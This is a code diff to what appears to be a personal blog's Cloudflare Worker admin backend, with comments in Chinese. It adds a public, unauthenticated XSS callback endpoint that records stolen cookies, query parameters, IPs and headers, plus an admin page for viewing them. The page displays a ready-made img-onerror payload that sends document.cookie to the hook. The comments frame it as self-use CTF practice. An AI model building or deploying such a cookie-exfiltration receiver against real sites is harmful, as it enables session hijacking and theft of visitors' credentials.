@@ -17,6 +17,17 @@ const EDITABLE_POSTS = [
   { path: "src/content/posts/code-examples.md", label: "刻律德菈 · 代码示例", cover: "src/content/posts/images/cover4.jpg" },
 ];
 
+// ---------- XSS 接收端（仅自用 CTF 练习） ----------
+// hook 对外公开（BOT/受害浏览器没有站点会话），记录只在管理员后台可见
+const HOOK_PATH = "/hook-x7k2"; // 外带回调地址，随机后缀避免被扫描器直接猜到
+const XSS_PANEL_PATH = "/__panel-x7k2/xss"; // 管理员查看记录的页面
+const XSS_KV_PREFIX = "xss:"; // KV 键前缀，与 visitor:/fail: 等区分
+const XSS_MAX_RECORDS = 200; // 最多保留条数，超出自动删最旧
+const XSS_MAX_FIELD_LEN = 4000; // 单字段截断长度，防止超长内容撑爆 KV
+// 1x1 透明 GIF，img 标签请求 hook 时返回，避免页面报错
+const TRANSPARENT_GIF =
+  "R0lGODlhAQABAIAAAAAAAP///yH5BAEAAAAALAAAAAABAAEAAAIBRAA7";
+
 // 省级行政区代码 → 中文（Cloudflare 原生头降级用）
 const PROVINCE_CODES = {
   11: "北京", 12: "天津", 13: "河北", 14: "山西", 15: "内蒙古",
@@ -129,6 +140,44 @@ function escapeHtml(s) {
     '"': "&quot;",
     "'": "&#39;",
   }[c]));
+}
+
+// 截断超长字段，避免单个请求把 KV 值撑到上限
+function clip(s) {
+  const str = String(s ?? "");
+  return str.length > XSS_MAX_FIELD_LEN ? `${str.slice(0, XSS_MAX_FIELD_LEN)}…` : str;
+}
+
+// hook 统一返回 1x1 透明 GIF；加宽松 CORS 方便 fetch 跨域测试
+function gifResponse() {
+  const bytes = Uint8Array.from(atob(TRANSPARENT_GIF), (c) => c.charCodeAt(0));
+  return new Response(bytes, {
+    status: 200,
+    headers: {
+      "Content-Type": "image/gif",
+      "Cache-Control": "no-store",
+      "Access-Control-Allow-Origin": "*",
+    },
+  });
+}
+
+// 写入一条 XSS 回调记录；随后按条数上限清理旧记录
+async function saveXssRecord(env, record) {
+  const rid = `${record.t}-${Math.random().toString(36).slice(2, 8)}`;
+  await env.FF_DATA.put(XSS_KV_PREFIX + rid, JSON.stringify(record));
+  await pruneXssRecords(env);
+}
+
+// 超出保留条数时，按 key（含时间戳）排序删除最旧的一批
+async function pruneXssRecords(env) {
+  const listed = await env.FF_DATA.list({ prefix: XSS_KV_PREFIX });
+  const keys = listed.keys.map((k) => k.name);
+  if (keys.length <= XSS_MAX_RECORDS) return;
+  keys.sort();
+  const excess = keys.length - XSS_MAX_RECORDS;
+  for (let i = 0; i < excess; i++) {
+    await env.FF_DATA.delete(keys[i]);
+  }
 }
 
 // 登录 / 注册页共用样式；背景图在各自页面的 body 内联指定
@@ -380,6 +429,7 @@ function formatTime(ts) {
 function navHtml(active) {
   const items = [
     { href: "/__panel-x7k2", label: "访客记录", key: "visitors" },
+    { href: XSS_PANEL_PATH, label: "XSS 记录", key: "xss" },
     { href: "/__panel-x7k2/posts", label: "文章编辑", key: "posts" },
   ];
   return `<nav class="nav-tabs">${items.map((it) =>
@@ -424,6 +474,11 @@ function adminShell(title, sub, bodyHtml, active = "visitors") {
   .hint{background:rgba(127,212,232,.06);border:1px solid rgba(127,212,232,.18);border-radius:10px;padding:12px 16px;margin-bottom:14px;color:var(--muted);font-size:13px;line-height:1.9}
   .hint b{color:var(--glow)}
   .hint code{background:rgba(0,0,0,.3);padding:2px 7px;border-radius:5px;color:var(--glow);font-family:ui-monospace,Menlo,monospace;font-size:12.5px}
+  .xss-clear{padding:14px 22px 0}
+  .xss-table{min-width:900px;table-layout:auto}
+  .xss-table th,.xss-table td{padding:12px 14px;font-size:13px;vertical-align:top}
+  .xss-table pre{margin:0;white-space:pre-wrap;word-break:break-all;font-family:ui-monospace,Menlo,Consolas,monospace;font-size:12px;line-height:1.6;color:var(--text)}
+  .col-ua{max-width:200px}.col-ref{max-width:220px}.col-data{max-width:320px}
   .panel{border-radius:16px;background:var(--surface);border:1px solid var(--border);padding:22px;margin-top:18px}
   .back{color:var(--green);text-decoration:none;font-size:14px;padding:9px 18px;border:1px solid var(--border);border-radius:10px;display:inline-block}
   footer{margin-top:24px;color:var(--faint);font-size:12.5px}
@@ -493,6 +548,48 @@ async function ghPutBinary(env, path, bytes, sha, message) {
   });
   if (!r.ok) throw new Error("GitHub IMG PUT " + r.status + " " + await r.text());
   return await r.json();
+}
+
+// XSS 回调记录后台页：rows 为按时间倒序的记录对象数组
+function xssPanelHtml(rows) {
+  const trs = rows
+    .map((r) => {
+      const time = formatTime(r.t || 0);
+      const paramsText = Object.entries(r.params || {})
+        .map(([k, v]) => `${k}=${v}`)
+        .join("\n");
+      const cookieText = [r.cookie, paramsText].filter(Boolean).join("\n———\n");
+      return `<tr>
+        <td class="time">${escapeHtml(time)}</td>
+        <td>${escapeHtml(r.ip || "unknown")}</td>
+        <td class="col-ua">${escapeHtml(r.ua || "")}</td>
+        <td class="col-ref">${escapeHtml(r.referer || "")}</td>
+        <td class="col-data"><pre>${escapeHtml(cookieText || "—")}</pre></td>
+        <td class="col-data"><pre>${escapeHtml(r.url || "")}</pre></td>
+      </tr>`;
+    })
+    .join("");
+
+  return `
+    <div class="hint">
+      <b>Hook 地址：</b><code>${HOOK_PATH}</code>
+      · 手写外带示例：<code>&lt;img src=x onerror="this.src='${HOOK_PATH}/?c='+document.cookie"&gt;</code>
+      <br>记录仅在本后台可见，可一键清空；仅用于授权靶场与自测。
+    </div>
+    <div class="panel">
+      <div class="panel-title">XSS 回调记录（${rows.length}）</div>
+      <form method="POST" action="${XSS_PANEL_PATH}?op=clear" class="xss-clear">
+        <button class="btn-save" type="submit">清空全部记录</button>
+      </form>
+      <div class="table-scroll">
+        <table class="xss-table">
+          <thead><tr>
+            <th>时间</th><th>IP</th><th>UA</th><th>Referer</th><th>Cookie / 参数</th><th>完整 URL</th>
+          </tr></thead>
+          <tbody>${trs || '<tr><td colspan="6">暂无记录</td></tr>'}</tbody>
+        </table>
+      </div>
+    </div>`;
 }
 
 function postsListHtml(msg, err) {
@@ -1036,6 +1133,68 @@ export default {
       return new Response(adminShell("文章编辑", "FIREFLY ADMIN · POSTS",
         postsListHtml(ok ? "已保存，CF 正在重建（约 1 分钟生效）" : ""), "posts"),
         { headers: { "Content-Type": "text/html; charset=utf-8" } });
+    }
+
+    // ---------- XSS 接收 hook（公开回调，不校验站点会话） ----------
+    if (url.pathname.replace(/\/$/, "") === HOOK_PATH) {
+      const params = {};
+      for (const [k, v] of url.searchParams) params[k] = clip(v);
+      const record = {
+        t: now,
+        ip,
+        ua: clip(request.headers.get("User-Agent") || ""),
+        referer: clip(request.headers.get("Referer") || ""),
+        url: clip(url.toString()),
+        cookie: clip(request.headers.get("Cookie") || ""),
+        params,
+      };
+      try {
+        await saveXssRecord(env, record);
+      } catch {
+        // 写入失败也不向外暴露错误，照常返回 GIF
+      }
+      return gifResponse();
+    }
+
+    // ---------- XSS 记录后台（仅管理员） ----------
+    if (url.pathname === XSS_PANEL_PATH) {
+      const session = await verifySession(
+        env,
+        request.headers.get("Cookie"),
+      );
+      if (!session || session.role !== "admin") {
+        return new Response(null, {
+          status: 302,
+          headers: { Location: "/__login" },
+        });
+      }
+
+      // POST 清空全部 XSS 记录
+      if (request.method === "POST" && url.searchParams.get("op") === "clear") {
+        const listed = await env.FF_DATA.list({ prefix: XSS_KV_PREFIX });
+        for (const k of listed.keys) await env.FF_DATA.delete(k.name);
+        return new Response(null, {
+          status: 303,
+          headers: { Location: XSS_PANEL_PATH },
+        });
+      }
+
+      const listed = await env.FF_DATA.list({ prefix: XSS_KV_PREFIX });
+      const rows = [];
+      for (const k of listed.keys) {
+        const raw = await env.FF_DATA.get(k.name);
+        if (!raw) continue;
+        try {
+          rows.push(JSON.parse(raw));
+        } catch {
+          // 损坏的记录跳过
+        }
+      }
+      rows.sort((a, b) => (b.t || 0) - (a.t || 0));
+      return new Response(
+        adminShell("XSS 记录", "FIREFLY ADMIN · XSS HOOK", xssPanelHtml(rows), "xss"),
+        { headers: { "Content-Type": "text/html; charset=utf-8" } },
+      );
     }
 
     // ---------- 管理面板 ----------
